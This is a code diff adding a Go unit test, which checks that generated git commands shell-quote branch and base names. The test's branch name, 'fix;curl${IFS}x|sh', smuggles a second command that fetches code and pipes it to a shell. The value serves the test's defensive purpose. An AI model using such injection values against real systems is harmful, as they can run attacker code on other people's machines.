@@ -142,3 +142,26 @@ func TestFinishingCommandsAreTheCommandsAFinishRuns(t *testing.T) {
 		t.Errorf("Commands = %q, want %q, as FinishBranch ran them", commands, want)
 	}
 }
+
+// A name git allows can hold what a shell reads as more than a word, and a
+// shown command is copied into a shell: each such argument is quoted, so the
+// command does what it says and nothing more.
+func TestCommandsQuoteANameAShellWouldSplit(t *testing.T) {
+	t.Parallel()
+
+	// Arrange
+	finishing := gitrepo.Finishing{Branch: "fix;curl${IFS}x|sh", Base: "it's", Remote: "origin"}
+
+	// Act
+	commands := finishing.Commands()
+
+	// Assert
+	want := []string{
+		"git -c checkout.defaultRemote=origin switch -- 'it'\\''s'",
+		"git pull --ff-only -- origin 'it'\\''s'",
+		"git branch -D -- 'fix;curl${IFS}x|sh'",
+	}
+	if !slices.Equal(commands, want) {
+		t.Errorf("Commands = %q, want %q", commands, want)
+	}
+}
